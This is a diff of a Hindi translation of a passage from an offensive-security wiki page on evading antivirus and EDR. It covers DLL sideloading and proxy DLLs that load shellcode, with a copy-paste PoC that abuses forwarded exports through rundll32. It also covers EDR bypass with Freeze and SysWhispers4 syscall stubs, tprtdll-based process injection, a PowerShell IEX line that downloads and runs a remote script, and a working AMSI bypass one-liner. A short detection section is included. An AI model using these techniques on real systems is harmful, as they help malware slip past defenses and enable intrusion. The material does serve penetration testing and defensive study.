+मैंने ये चरण अपनाए:
 
 ```
 1. Find an application vulnerable to DLL Sideloading (siofra or using Process Hacker)
@@ -157,7 +157,7 @@ Get-ChildItem -Path "C:\Program Files\" -Filter *.exe -Recurse -File -Name| ForE
 4. Use SharpDLLProxy to create the proxy dll (.\SharpDllProxy.exe --dll .\mimeTools.dll --payload .\demon.bin)
 ```
 
-अंतिम command से हमें 2 files मिलेंगी: एक DLL source code template और मूल renamed DLL।
+आख़िरी कमांड से हमें 2 फ़ाइलें मिलेंगी: एक DLL स्रोत कोड टेम्पलेट और मूल DLL का नाम बदलकर बनाई गई फ़ाइल।
 
 <figure><img src="../images/sharpdllproxy.gif" alt=""><figcaption></figcaption></figure>
 
@@ -165,29 +165,29 @@ Get-ChildItem -Path "C:\Program Files\" -Filter *.exe -Recurse -File -Name| ForE
 5. Create a new visual studio project (C++ DLL), paste the code generated by SharpDLLProxy (Under output_dllname/dllname_pragma.c) and compile. Now you should have a proxy dll which will load the shellcode you've specified and also forward any calls to the original DLL.
 ```
 
-ये परिणाम हैं:
+ये नतीजे हैं:
 
 <figure><img src="../images/dll_sideloading_demo.gif" alt=""><figcaption></figcaption></figure>
 
-हमारे shellcode ([SGN](https://github.com/EgeBalci/sgn) से encoded) और proxy DLL, दोनों की [antiscan.me](https://antiscan.me) पर Detection rate 0/26 है! मैं इसे सफलता कहूँगा।
+हमारे shellcode ([SGN](https://github.com/EgeBalci/sgn) से एन्कोड किया गया) और proxy DLL, दोनों की [antiscan.me](https://antiscan.me) पर 0/26 डिटेक्शन दर है।! मैं इसे सफल कहूँगा।
 
 <figure><img src="../images/image (193).png" alt=""><figcaption></figcaption></figure>
 
 > [!TIP]
-> मैं **ज़ोरदार सिफ़ारिश करता हूँ** कि आप DLL Sideloading के बारे में [S3cur3Th1sSh1t का twitch VOD](https://www.twitch.tv/videos/1644171543) और हमने जिस विषय पर चर्चा की है, उसे अधिक गहराई से समझने के लिए [ippsec का वीडियो](https://www.youtube.com/watch?v=3eROsG_WNpE) देखें।
+> मैं आपको [S3cur3Th1sSh1t की Twitch VOD](https://www.twitch.tv/videos/1644171543) देखने की **पुरज़ोर सलाह** देता हूँ, जिसमें DLL Sideloading के बारे में बताया गया है। साथ ही, हमने जिस विषय पर चर्चा की है उसे और विस्तार से समझने के लिए [ippsec का वीडियो](https://www.youtube.com/watch?v=3eROsG_WNpE) भी देखें।
 
-### Forwarded Exports का दुरुपयोग (ForwardSideLoading)
+### <span class="translation-source-anchor" id="abusing-forwarded-exports-forwardsideloading"></span>फ़ॉरवर्ड किए गए एक्सपोर्ट का दुरुपयोग (ForwardSideLoading)
 
-Windows PE modules ऐसे functions export कर सकते हैं जो वास्तव में "forwarders" होते हैं: code की ओर संकेत करने के बजाय, export entry में `TargetDll.TargetFunc` के रूप में एक ASCII string होती है। जब कोई caller export को resolve करता है, तो Windows loader:
+Windows PE मॉड्यूल ऐसे फ़ंक्शन एक्सपोर्ट कर सकते हैं जो वास्तव में "forwarder" होते हैं: कोड की ओर संकेत करने के बजाय, एक्सपोर्ट एंट्री में `TargetDll.TargetFunc` के रूप में एक ASCII स्ट्रिंग होती है। जब कोई कॉलर एक्सपोर्ट को हल करता है, तो Windows लोडर यह करेगा:
 
-- `TargetDll` को load करेगा, यदि वह पहले से load न हो
-- उसमें से `TargetFunc` को resolve करेगा
+- अगर `TargetDll` पहले से लोड न हो, तो उसे लोड करेगा
+- उससे `TargetFunc` को हल करेगा
 
-समझने योग्य मुख्य व्यवहार:
-- यदि `TargetDll` एक KnownDLL है, तो उसे protected KnownDLLs namespace (जैसे ntdll, kernelbase, ole32) से दिया जाता है।<sup>[[15]](#references)</sup>
-- यदि `TargetDll` एक KnownDLL नहीं है, तो सामान्य DLL search order का उपयोग किया जाता है, जिसमें उस module की directory भी शामिल होती है जो forward resolution कर रहा है।
+समझने के लिए मुख्य व्यवहार:
+- अगर `TargetDll` एक KnownDLL है, तो उसे सुरक्षित KnownDLLs नेमस्पेस से लिया जाता है (जैसे, ntdll, kernelbase, ole32)।<sup>[[15]](#references)</sup>
+- अगर `TargetDll` KnownDLL नहीं है, तो सामान्य DLL खोज क्रम का उपयोग होता है, जिसमें वह मॉड्यूल डायरेक्टरी भी शामिल है जो फ़ॉरवर्ड रिज़ॉल्यूशन कर रहा है।
 
-इससे एक indirect sideloading primitive संभव होता है: ऐसी signed DLL खोजें जो किसी ऐसे module name को function forward करती हो जो KnownDLL नहीं है, फिर उस signed DLL के साथ attacker-controlled DLL रखें जिसका नाम ठीक forwarded target module जैसा हो। Forwarded export invoke होने पर, loader forward को resolve करके उसी directory से आपकी DLL load करता है और आपका DllMain execute करता है।<sup>[[13]](#references)</sup>
+इससे अप्रत्यक्ष sideloading का एक तरीका संभव होता है: ऐसी हस्ताक्षरित DLL खोजें जो किसी फ़ंक्शन को ऐसे मॉड्यूल नाम पर फ़ॉरवर्ड करती हो जो KnownDLL न हो, फिर उस हस्ताक्षरित DLL के साथ ही हमलावर के नियंत्रण वाली DLL रखें, जिसका नाम फ़ॉरवर्ड किए गए लक्ष्य मॉड्यूल के नाम से बिल्कुल मेल खाता हो। जब फ़ॉरवर्ड किए गए एक्सपोर्ट को कॉल किया जाता है, तो लोडर फ़ॉरवर्ड को हल करके उसी डायरेक्टरी से आपकी DLL लोड करता है और आपका DllMain निष्पादित करता है।<sup>[[13]](#references)</sup>
 
 Windows 11 पर देखा गया उदाहरण:
 
@@ -195,14 +195,14 @@ Windows 11 पर देखा गया उदाहरण:
 keyiso.dll KeyIsoSetAuditingInterface -> NCRYPTPROV.SetAuditingInterface
 ```
 
-`NCRYPTPROV.dll` KnownDLL नहीं है, इसलिए इसे सामान्य search order के ज़रिए resolve किया जाता है।
+`NCRYPTPROV.dll` KnownDLL नहीं है, इसलिए इसे सामान्य खोज क्रम के ज़रिए हल किया जाता है।
 
-PoC (copy-paste):
-1) Signed system DLL को किसी writable folder में copy करें
+PoC (कॉपी-पेस्ट):
+1) हस्ताक्षरित सिस्टम DLL को लिखने योग्य फ़ोल्डर में कॉपी करें
 ```
 copy C:\Windows\System32\keyiso.dll C:\test\
 ```
-2) उसी फ़ोल्डर में एक malicious `NCRYPTPROV.dll` रखें। Code execution पाने के लिए एक न्यूनतम `DllMain` पर्याप्त है; `DllMain` को trigger करने के लिए आपको forwarded function को implement करने की ज़रूरत नहीं है।
+2) उसी फ़ोल्डर में एक दुर्भावनापूर्ण `NCRYPTPROV.dll` रखें। कोड निष्पादन पाने के लिए एक न्यूनतम DllMain पर्याप्त है; DllMain को ट्रिगर करने के लिए आपको फ़ॉरवर्ड किए गए फ़ंक्शन को लागू करने की ज़रूरत नहीं है।
 ```c
 // x64: x86_64-w64-mingw32-gcc -shared -o NCRYPTPROV.dll ncryptprov.c
 #include <windows.h>
@@ -214,36 +214,36 @@ BOOL WINAPI DllMain(HINSTANCE hinst, DWORD reason, LPVOID reserved){
     return TRUE;
 }
 ```
-3) signed LOLBin का उपयोग करके forward को trigger करें:
+3) हस्ताक्षरित LOLBin से फ़ॉरवर्ड ट्रिगर करें:
 ```
 rundll32.exe C:\test\keyiso.dll, KeyIsoSetAuditingInterface
 ```
 
 देखा गया व्यवहार:
-- rundll32 (signed), side-by-side `keyiso.dll` (signed) को लोड करता है
-- `KeyIsoSetAuditingInterface` को resolve करते समय, loader forward को `NCRYPTPROV.SetAuditingInterface` तक follow करता है
-- फिर loader, `C:\test` से `NCRYPTPROV.dll` लोड करता है और उसका `DllMain` execute करता है
-- अगर `SetAuditingInterface` implement नहीं किया गया है, तो "missing API" error `DllMain` के चलने के बाद ही मिलेगा
+- rundll32 (हस्ताक्षरित) साइड-बाय-साइड `keyiso.dll` (हस्ताक्षरित) लोड करता है
+- `KeyIsoSetAuditingInterface` को हल करते समय, लोडर फ़ॉरवर्ड का अनुसरण करके `NCRYPTPROV.SetAuditingInterface` तक पहुँचता है
+- इसके बाद लोडर `C:\test` से `NCRYPTPROV.dll` लोड करता है और उसका `DllMain` निष्पादित करता है
+- यदि `SetAuditingInterface` लागू नहीं है, तो "missing API" त्रुटि तब तक नहीं मिलेगी, जब तक `DllMain` पहले ही चल न चुका हो
 
-Hunting के सुझाव:
-- ऐसे forwarded exports पर ध्यान दें जिनका target module KnownDLL न हो। KnownDLLs की सूची `HKLM\SYSTEM\CurrentControlSet\Control\Session Manager\KnownDLLs` के अंतर्गत है।
-- आप इन जैसे tools से forwarded exports enumerate कर सकते हैं:
+जाँच के सुझाव:
+- ऐसे फ़ॉरवर्ड किए गए एक्सपोर्ट पर ध्यान दें जिनका लक्ष्य मॉड्यूल KnownDLL न हो। KnownDLLs यहाँ सूचीबद्ध हैं: `HKLM\SYSTEM\CurrentControlSet\Control\Session Manager\KnownDLLs`।
+- आप ऐसे टूल का उपयोग करके फ़ॉरवर्ड किए गए एक्सपोर्ट की गणना कर सकते हैं:
 ```
 dumpbin /exports C:\Windows\System32\keyiso.dll
 # forwarders appear with a forwarder string e.g., NCRYPTPROV.SetAuditingInterface
 ```
-- उम्मीदवारों को खोजने के लिए Windows 11 forwarder inventory देखें: https://hexacorn.com/d/apis_fwd.txt<sup>[[14]](#references)</sup>
+- उम्मीदवार खोजने के लिए Windows 11 फ़ॉरवर्डर इन्वेंटरी देखें: https://hexacorn.com/d/apis_fwd.txt<sup>[[14]](#references)</sup>
 
-Detection/defense के सुझाव:
-- LOLBins (जैसे, rundll32.exe) द्वारा non-system paths से signed DLLs लोड करने पर निगरानी रखें, और फिर उसी directory से समान base name वाले non-KnownDLLs लोड होने पर भी निगरानी करें
-- ऐसे process/module chains पर alert करें: `rundll32.exe` → non-system `keyiso.dll` → user-writable paths के तहत `NCRYPTPROV.dll`
-- code integrity policies (WDAC/AppLocker) लागू करें और application directories में write+execute को deny करें
+पहचान/बचाव के उपाय:
+- ऐसे LOLBins (उदा., rundll32.exe) पर नज़र रखें जो गैर-सिस्टम पथों से हस्ताक्षरित DLL लोड करते हैं, और फिर उसी डायरेक्टरी से समान बेस नाम वाले गैर-KnownDLL लोड करते हैं
+- इस तरह की प्रोसेस/मॉड्यूल श्रृंखलाओं पर अलर्ट करें: `rundll32.exe` → गैर-सिस्टम `keyiso.dll` → उपयोगकर्ता द्वारा लिखे जा सकने वाले पथों के अंतर्गत `NCRYPTPROV.dll`
+- कोड इंटीग्रिटी नीतियाँ (WDAC/AppLocker) लागू करें और एप्लिकेशन डायरेक्टरी में लिखने+निष्पादित करने पर रोक लगाएँ
 
-## [**Freeze**](https://github.com/optiv/Freeze)
+## <span class="translation-source-anchor" id="freeze"></span>[**रोकें**](https://github.com/optiv/Freeze)
 
-`Freeze suspended processes, direct syscalls और alternative execution methods का उपयोग करके EDRs को bypass करने के लिए एक payload toolkit है`
+`Freeze is a payload toolkit for bypassing EDRs using suspended processes, direct syscalls, and alternative execution methods`
 
-आप Freeze का उपयोग अपने shellcode को stealthy तरीके से load और execute करने के लिए कर सकते हैं।
+आप अपने शेलकोड को गुप्त तरीके से लोड और निष्पादित करने के लिए Freeze का उपयोग कर सकते हैं।
 
 ```
 Git clone the Freeze repo and build it (git clone https://github.com/optiv/Freeze.git && cd Freeze && go build Freeze.go)
@@ -255,22 +255,22 @@ Git clone the Freeze repo and build it (git clone https://github.com/optiv/Freez
 <figure><img src="../images/freeze_demo_hacktricks.gif" alt=""><figcaption></figcaption></figure>
 
 > [!TIP]
-> Evasion बस बिल्ली और चूहे का खेल है। आज जो काम करता है, वह कल detect हो सकता है, इसलिए कभी भी केवल एक tool पर निर्भर न रहें। अगर संभव हो, तो कई evasion techniques को chain करके इस्तेमाल करें।
+> बचाव से बचना बिल्ली और चूहे का खेल है—आज जो काम करता है, कल उसका पता लगाया जा सकता है। इसलिए कभी भी केवल एक टूल पर निर्भर न रहें; यदि संभव हो, तो कई बचाव-तकनीकों को जोड़ने की कोशिश करें।
 
-## Direct/Indirect Syscalls और SSN Resolution (SysWhispers4)
+## <span class="translation-source-anchor" id="directindirect-syscalls--ssn-resolution-syswhispers4"></span>डायरेक्ट/इनडायरेक्ट Syscalls और SSN रिज़ॉल्यूशन (SysWhispers4)
 
-EDRs अक्सर `ntdll.dll` के syscall stubs पर **user-mode inline hooks** लगाते हैं। इन hooks को bypass करने के लिए, आप **direct** या **indirect** syscall stubs generate कर सकते हैं, जो सही **SSN** (System Service Number) load करते हैं और hooked export entrypoint को execute किए बिना kernel mode में transition करते हैं।<sup>[[32]](#references)</sup>
+EDR अक्सर `ntdll.dll` syscall stubs पर **यूज़र-मोड inline hooks** लगाते हैं। उन हुक्स को बायपास करने के लिए, आप ऐसे **डायरेक्ट** या **इनडायरेक्ट** सिस्टम कॉल स्टब जनरेट कर सकते हैं जो सही **SSN** (सिस्टम सेवा संख्या) लोड करें और हुक किए गए एक्सपोर्ट एंट्री पॉइंट को निष्पादित किए बिना कर्नेल मोड में जाएँ।<sup>[[32]](#references)</sup>
 
-**Invocation विकल्प:**
-- **Direct (embedded)**: generated stub में `syscall`/`sysenter`/`SVC #0` instruction emit करें (`ntdll` export hit नहीं होगा)।
-- **Indirect**: `ntdll` के भीतर मौजूद `syscall` gadget पर jump करें, ताकि kernel transition ऐसा दिखे मानो वह `ntdll` से आया हो (heuristic evasion के लिए उपयोगी); **randomized indirect** हर call पर pool से एक gadget चुनता है।
-- **Egg-hunt**: disk पर static `0F 05` opcode sequence embed करने से बचें; runtime पर syscall sequence resolve करें।
+**आह्वान के विकल्प:**
+- **डायरेक्ट (एम्बेडेड)**: जनरेट किए गए stub में `syscall`/`sysenter`/`SVC #0` निर्देश उत्सर्जित करें (`ntdll` export को हिट किए बिना)।
+- **इनडायरेक्ट**: `ntdll` के भीतर किसी मौजूदा `syscall` gadget पर jump करें, ताकि कर्नेल ट्रांज़िशन `ntdll` से शुरू होता हुआ दिखाई दे (अनुमान-आधारित पहचान से बचने के लिए उपयोगी); **रैंडमाइज़्ड इनडायरेक्ट** हर कॉल पर पूल से एक gadget चुनता है।
+- **Egg-hunt**: डिस्क पर स्थिर `0F 05` opcode sequence एम्बेड करने से बचें; रनटाइम पर syscall sequence का पता लगाएँ।
 
-**Hooks से सुरक्षित SSN resolution strategies:**
-- **FreshyCalls (VA sort)**: stub bytes पढ़ने के बजाय, syscall stubs को virtual address के आधार पर sort करके SSNs का अनुमान लगाएँ।
-- **SyscallsFromDisk**: एक clean `\KnownDlls\ntdll.dll` map करें, उसके `.text` से SSNs पढ़ें, फिर उसे unmap करें (सभी in-memory hooks को bypass करता है)।
-- **RecycledGate**: VA-sorted SSN inference को opcode validation के साथ जोड़ें, जब stub clean हो; hooked होने पर VA inference पर वापस जाएँ।
-- **HW Breakpoint**: `syscall` instruction पर DR0 set करें और runtime पर `EAX` से SSN capture करने के लिए VEH का उपयोग करें, hooked bytes को parse किए बिना।
+**हुक-प्रतिरोधी SSN समाधान रणनीतियाँ:**
+- **FreshyCalls (VA sort)**: स्टब बाइट्स पढ़ने के बजाय सिस्टम कॉल स्टब्स को वर्चुअल एड्रेस के अनुसार क्रमबद्ध करके SSN का अनुमान लगाएँ।
+- **SyscallsFromDisk**: एक साफ़ `\KnownDlls\ntdll.dll` मैप करें, उसके `.text` से SSN पढ़ें, फिर उसे अनमैप करें (मेमोरी में मौजूद सभी हुक बायपास होते हैं)।
+- **RecycledGate**: जब स्टब साफ़ हो, तो VA-क्रमबद्ध SSN अनुमान को opcode सत्यापन के साथ मिलाएँ; हुक होने पर VA अनुमान पर लौटें।
+- **HW Breakpoint**: `syscall` निर्देश पर DR0 सेट करें और रनटाइम पर `EAX` से SSN कैप्चर करने के लिए VEH का उपयोग करें—हुक की गई बाइट्स को पार्स किए बिना।
 
 SysWhispers4 के उपयोग का उदाहरण:
 ```bash
@@ -284,65 +284,65 @@ python syswhispers.py --preset injection --method indirect --resolve from_disk -
 python syswhispers.py --functions NtAllocateVirtualMemory,NtCreateThreadEx --resolve hw_breakpoint
 ```
 
-Clean x64 `ntdll` syscall exports को SSN के लिए parse करते समय, `4C 8B D1 B8` (`mov r10, rcx; mov eax, imm32`) और इसी sequence से पहले `F3 0F 1E FA` (`endbr64`) वाले रूप—दोनों को स्वीकार करें। दूसरा रूप CET-prefixed stub है: जो parser यह मानता है कि SSN हमेशा एक ही fixed offset पर होगा, वह इसे miss कर देगा। अगर indirect-syscall initialization विफल हो जाता है और loader `GetProcAddress` पर वापस जाता है, तो उन exports के ज़रिए की गई calls फिर से user-mode hooks से टकरा सकती हैं।<sup>[[54]](#references)</sup>
+SSN के लिए साफ़ x64 `ntdll` syscall एक्सपोर्ट पार्स करते समय, `4C 8B D1 B8` (`mov r10, rcx; mov eax, imm32`) और उससे पहले `F3 0F 1E FA` (`endbr64`) वाला समान क्रम—दोनों स्वीकार करें। बाद वाला CET-प्रीफ़िक्स्ड स्टब है: ऐसा पार्सर जो मानता है कि SSN हमेशा एक ही निश्चित ऑफ़सेट पर होता है, उसे पहचान नहीं पाएगा। यदि इनडायरेक्ट-सिस्कॉल इनिशियलाइज़ेशन विफल हो जाता है और लोडर `GetProcAddress` पर वापस लौटता है, तो उन एक्सपोर्ट के ज़रिए की गई कॉल फिर से यूज़र-मोड हुक का सामना कर सकती हैं।<sup>[[54]](#references)</sup>
 
-### `tprtdll.dll` में Alternate syscall exports
+### <span class="translation-source-anchor" id="alternate-syscall-exports-in-tprtdlldll"></span>`tprtdll.dll` में वैकल्पिक syscall एक्सपोर्ट
 
-प्रोजेक्ट के अनुसार, `tprtdll.dll` एक Microsoft-signed DLL है, जो Windows 11 build 26100 और उसके बाद के संस्करणों में `C:\Windows\System32\` में मौजूद होती है। इसके code addresses, `ntdll.dll` के code addresses से अलग होते हैं; इसलिए जो hook केवल `ntdll` syscall entrypoint को patch करता है, वह उससे मेल खाने वाले `tprtdll` stub को patch नहीं करता। ऊपर बताए गए SSN-resolution तरीकों के विपरीत, इस तरीके में `tprtdll.dll` load करके `GetProcAddress` के ज़रिए उपलब्ध `Nt*` या `Zw*` export को सीधे call किया जाता है। जाँच लें कि DLL और ज़रूरी exports मौजूद हैं, और सही NT function prototypes का उपयोग करें।<sup>[[55]](#references)</sup>
+प्रोजेक्ट के अनुसार, `tprtdll.dll` Microsoft द्वारा हस्ताक्षरित DLL है और Windows 11 बिल्ड 26100 तथा उसके बाद के संस्करणों में `C:\Windows\System32\` में मौजूद है। इसके कोड एड्रेस `ntdll.dll` से अलग हैं, इसलिए केवल `ntdll` syscall एंट्रीपॉइंट को पैच करने वाला हुक इसके संबंधित `tprtdll` स्टब को पैच नहीं करता। ऊपर बताई गई SSN-समाधान विधियों के विपरीत, यह तरीका `tprtdll.dll` लोड करता है और उपलब्ध `Nt*` या `Zw*` एक्सपोर्ट को सीधे `GetProcAddress` के ज़रिए कॉल करता है। जाँचें कि DLL और ज़रूरी एक्सपोर्ट मौजूद हैं, और उपयुक्त NT फ़ंक्शन प्रोटोटाइप का उपयोग करें।<sup>[[55]](#references)</sup>
 
-Self-injection PoC, RW memory allocate करने के लिए `tprtdll!NtAllocateVirtualMemoryEx` का उपयोग करता है, `memcpy` से bytes copy करता है, `tprtdll!ZwProtectVirtualMemory` से region को RX में बदलता है, और `tprtdll!RtlCreateUserThread` से thread शुरू करता है।<sup>[[56]](#references)</sup> Cross-process variant के लिए एक accessible target process handle चाहिए और copy के लिए `WriteProcessMemory` का उपयोग होता है।<sup>[[57]](#references)</sup> प्रोजेक्ट की export inventory में `NtOpenProcess`, `NtWriteVirtualMemory`, और `NtCreateThreadEx` मौजूद नहीं हैं, इसलिए injection के हर operation के लिए alternate export का उपयोग नहीं किया जा सकता।<sup>[[55]](#references)</sup>
+सेल्फ-इंजेक्शन PoC, RW मेमोरी आवंटित करने के लिए `tprtdll!NtAllocateVirtualMemoryEx` का उपयोग करता है, बाइट्स को `memcpy` से कॉपी करता है, क्षेत्र को `tprtdll!ZwProtectVirtualMemory` की मदद से RX में बदलता है, और `tprtdll!RtlCreateUserThread` की मदद से थ्रेड शुरू करता है।<sup>[[56]](#references)</sup> क्रॉस-प्रोसेस वैरिएंट के लिए सुलभ लक्ष्य-प्रोसेस हैंडल की ज़रूरत होती है और कॉपी करने के लिए `WriteProcessMemory` का उपयोग किया जाता है।<sup>[[57]](#references)</sup> प्रोजेक्ट की एक्सपोर्ट सूची में `NtOpenProcess`, `NtWriteVirtualMemory` और `NtCreateThreadEx` नहीं हैं, इसलिए इंजेक्शन की हर कार्रवाई वैकल्पिक एक्सपोर्ट का उपयोग नहीं कर सकती।<sup>[[55]](#references)</sup>
 
-यह PoC यह साबित नहीं करता कि `RtlCreateUserThread` एक direct syscall stub है या केवल इसलिए कि export को `tprtdll` से resolve किया गया, उसके internal calls `ntdll` hooks से बचते हैं।<sup>[[56]](#references)</sup> Cross-process उदाहरण में `WinExec` और `ExitThread` के वे addresses भी शामिल हैं जिन्हें injector में resolve किया गया है; उदाहरण का payload काम करने के लिए वे addresses target में valid होने चाहिए।<sup>[[57]](#references)</sup>
+PoC यह साबित नहीं करता कि `RtlCreateUserThread` डायरेक्ट syscall स्टब है या कि एक्सपोर्ट को `tprtdll` से हल किए जाने भर से उसकी आंतरिक कॉल `ntdll` हुक से बच जाती हैं।<sup>[[56]](#references)</sup> क्रॉस-प्रोसेस उदाहरण में इंजेक्टर में हल किए गए `WinExec` और `ExitThread` एड्रेस भी शामिल हैं; उदाहरण के पेलोड को काम करने के लिए ये एड्रेस लक्ष्य में मान्य होने चाहिए।<sup>[[57]](#references)</sup>
 
-यह केवल संबंधित `ntdll` exports तक सीमित hooks को bypass करता है; यह syscalls को kernel-level monitoring से नहीं छिपाता।<sup>[[55]](#references)</sup> ऐसे injection route के लिए जो इसके बजाय remote writes और नए threads से बचता है, [Thread Name-Calling and Waiting Thread Hijacking](windows-process-injection-thread-name-calling-waiting-thread-hijacking.md) देखें।
+यह केवल संबंधित `ntdll` एक्सपोर्ट तक सीमित हुक को बायपास करता है; यह syscall को कर्नेल-स्तरीय निगरानी से नहीं छिपाता।<sup>[[55]](#references)</sup> ऐसे इंजेक्शन तरीके के लिए जो रिमोट राइट और नए थ्रेड बनाने से बचता है, देखें [थ्रेड नेम-कॉलिंग और वेटिंग थ्रेड हाइजैकिंग](windows-process-injection-thread-name-calling-waiting-thread-hijacking.md)।
 
-## AMSI (Anti-Malware Scan Interface)
+## <span class="translation-source-anchor" id="amsi-anti-malware-scan-interface"></span>AMSI (एंटी-मैलवेयर स्कैन इंटरफ़ेस)
 
-AMSI को "[fileless malware](https://en.wikipedia.org/wiki/Fileless_malware)" रोकने के लिए बनाया गया था। शुरुआत में, AVs केवल **disk पर मौजूद files** scan कर सकते थे; इसलिए अगर आप किसी तरह payloads को **सीधे memory में** execute कर पाते, तो AV उसे रोकने के लिए कुछ नहीं कर सकता था, क्योंकि उसे पर्याप्त visibility नहीं मिलती थी।
+AMSI को "[फ़ाइल-रहित मैलवेयर](https://en.wikipedia.org/wiki/Fileless_malware)" को रोकने के लिए बनाया गया था। शुरुआत में AV केवल **डिस्क पर मौजूद फ़ाइलों** को स्कैन कर सकते थे, इसलिए यदि आप किसी तरह पेलोड को **सीधे मेमोरी में** चला पाते, तो AV उसे रोकने के लिए कुछ नहीं कर सकता था, क्योंकि उसके पास पर्याप्त दृश्यता नहीं थी।
 
-AMSI feature Windows के इन components में integrated है।
+Windows के इन घटकों में AMSI सुविधा एकीकृत है।
 
-- User Account Control, या UAC (EXE, COM, MSI, या ActiveX installation का elevation)
-- PowerShell (scripts, interactive use, और dynamic code evaluation)
+- उपयोगकर्ता खाता नियंत्रण, या UAC (EXE, COM, MSI, या ActiveX इंस्टॉलेशन का उन्नयन)
+- PowerShell (स्क्रिप्ट, इंटरैक्टिव उपयोग और डायनामिक कोड मूल्यांकन)
 - Windows Script Host (wscript.exe और cscript.exe)
 - JavaScript और VBScript
-- Office VBA macros
+- Office VBA मैक्रो
 
-यह antivirus solutions को script contents ऐसे रूप में उपलब्ध कराकर script behavior inspect करने देता है, जिसमें वे unencrypted और unobfuscated होते हैं।
+यह स्क्रिप्ट की सामग्री को ऐसे रूप में उजागर करके एंटीवायरस समाधानों को स्क्रिप्ट के व्यवहार की जाँच करने देता है, जो अनएन्क्रिप्टेड और बिना छिपाव वाला हो।
 
-`IEX (New-Object Net.WebClient).DownloadString('https://raw.githubusercontent.com/PowerShellMafia/PowerSploit/master/Recon/PowerView.ps1')` चलाने पर Windows Defender में यह alert दिखाई देगा।
+`IEX (New-Object Net.WebClient).DownloadString('https://raw.githubusercontent.com/PowerShellMafia/PowerSploit/master/Recon/PowerView.ps1')` चलाने पर Windows Defender में निम्नलिखित अलर्ट दिखाई देगा।
 
 <figure><img src="../images/image (1135).png" alt=""><figcaption></figcaption></figure>
 
-ध्यान दें कि यह `amsi:` जोड़ता है और फिर उस executable का path देता है जिससे script चली थी—इस मामले में, powershell.exe।
+ध्यान दें कि यह पहले `amsi:` जोड़ता है और फिर उस निष्पादन योग्य का पथ, जिससे स्क्रिप्ट चली थी—इस मामले में, powershell.exe
 
-हमने disk पर कोई file नहीं डाली, फिर भी AMSI की वजह से memory में पकड़े गए।
+हमने डिस्क पर कोई फ़ाइल नहीं डाली, फिर भी AMSI के कारण मेमोरी में ही पकड़े गए।
 
-इसके अलावा, **.NET 4.8** से C# code भी AMSI के ज़रिए चलाया जाता है। इससे in-memory execution के लिए `Assembly.Load(byte[])` का उपयोग भी प्रभावित होता है। इसी कारण, अगर आप AMSI से बचते हुए in-memory execution करना चाहते हैं, तो .NET के पुराने versions (जैसे 4.7.2 या उससे नीचे) उपयोग करने की सलाह दी जाती है।
+इसके अलावा, **.NET 4.8** से शुरू होकर, C# कोड भी AMSI से होकर गुजरता है। इसका असर `Assembly.Load(byte[])` पर भी पड़ता है, जिसका उपयोग मेमोरी में निष्पादन लोड करने के लिए किया जाता है। इसीलिए, अगर आप मेमोरी में निष्पादन के लिए AMSI से बचना चाहते हैं, तो .NET के पुराने संस्करणों (जैसे 4.7.2 या उससे नीचे) का उपयोग करने की सलाह दी जाती है।
 
 AMSI से बचने के कुछ तरीके हैं:
 
-- **Obfuscation**
+- **छिपाव (Obfuscation)**
 
-AMSI मुख्यतः static detections पर काम करता है, इसलिए load करने की कोशिश में इस्तेमाल होने वाली scripts को बदलना detection से बचने का एक अच्छा तरीका हो सकता है।
+चूँकि AMSI मुख्यतः स्थिर पहचान के आधार पर काम करता है, इसलिए जिन स्क्रिप्टों को आप लोड करने की कोशिश करते हैं, उनमें बदलाव करना पहचान से बचने का अच्छा तरीका हो सकता है।
 
-हालाँकि, AMSI कई layers होने पर भी scripts को unobfuscate कर सकता है, इसलिए obfuscation को कैसे किया गया है, उसके आधार पर यह खराब विकल्प हो सकता है। इस वजह से इससे बचना इतना सीधा नहीं है। हालाँकि, कभी-कभी कुछ variable names बदलना ही काफ़ी होता है; यह इस बात पर निर्भर करता है कि किसी चीज़ को कितना flag किया गया है।
+हालाँकि, AMSI में स्क्रिप्टों की कई परतों वाले छिपाव को भी हटाने की क्षमता है, इसलिए इसे किस तरह किया गया है, उसके आधार पर छिपाव एक खराब विकल्प हो सकता है। इससे बच निकलना इतना सीधा नहीं रहता। हालाँकि, कभी-कभी आपको बस कुछ वेरिएबल नाम बदलने होते हैं और काम हो जाता है—इसलिए यह इस बात पर निर्भर करता है कि किसी चीज़ को किस हद तक फ़्लैग किया गया है।
 
-- **AMSI Bypass**
+- **AMSI बायपास**
 
-AMSI को powershell (और cscript.exe, wscript.exe आदि) process में DLL load करके implement किया जाता है, इसलिए unprivileged user के रूप में चलने पर भी इसके साथ आसानी से छेड़छाड़ की जा सकती है। AMSI के implementation की इस खामी के कारण, researchers ने AMSI scanning से बचने के कई तरीके खोजे हैं।
+चूँकि AMSI, PowerShell (और cscript.exe, wscript.exe आदि) प्रक्रिया में DLL लोड करके लागू किया जाता है, इसलिए बिना विशेषाधिकार वाले उपयोगकर्ता के रूप में चलते हुए भी इसमें आसानी से छेड़छाड़ की जा सकती है। AMSI के कार्यान्वयन की इस खामी के कारण, शोधकर्ताओं ने AMSI स्कैनिंग से बचने के कई तरीके खोजे हैं।
 
-**Error को ज़बरदस्ती उत्पन्न करना**
+**त्रुटि उत्पन्न करना**
 
-AMSI initialization को विफल करने पर (`amsiInitFailed`), current process के लिए कोई scan शुरू नहीं होगा। इसे सबसे पहले [Matt Graeber](https://twitter.com/mattifestation) ने disclose किया था और इसके व्यापक उपयोग को रोकने के लिए Microsoft ने एक signature विकसित किया है।
+AMSI इनिशियलाइज़ेशन को विफल करने (amsiInitFailed) से मौजूदा प्रक्रिया के लिए कोई स्कैन शुरू नहीं होगा। इसे मूल रूप से [Matt Graeber](https://twitter.com/mattifestation) ने सार्वजनिक किया था और Microsoft ने इसके व्यापक उपयोग को रोकने के लिए एक सिग्नेचर विकसित किया है।
 
 ```bash
 [Ref].Assembly.GetType('System.Management.Automation.AmsiUtils').GetField('amsiInitFailed','NonPublic,Static').SetValue($null,$true)
 ```
 
-AMSI को मौजूदा powershell process के लिए अनुपयोगी बनाने के लिए powershell code की बस एक line ही काफ़ी थी। बेशक, इस line को AMSI ने ही flag कर दिया है, इसलिए इस technique का इस्तेमाल करने के लिए इसमें कुछ बदलाव करना ज़रूरी है।
+AMSI को मौजूदा PowerShell प्रक्रिया में अनुपयोगी बनाने के लिए PowerShell कोड की बस एक पंक्ति की ज़रूरत थी। बेशक, इस पंक्ति को AMSI ने खुद फ़्लैग कर दिया है, इसलिए इस तकनीक का उपयोग करने के लिए कुछ बदलाव करने होंगे।
 
-यहाँ एक modified AMSI bypass है, जिसे मैंने इस [Github Gist](https://gist.github.com/r00t-3xp10it/a0c6a368769eec3d3255d4814802b5db) से लिया है।
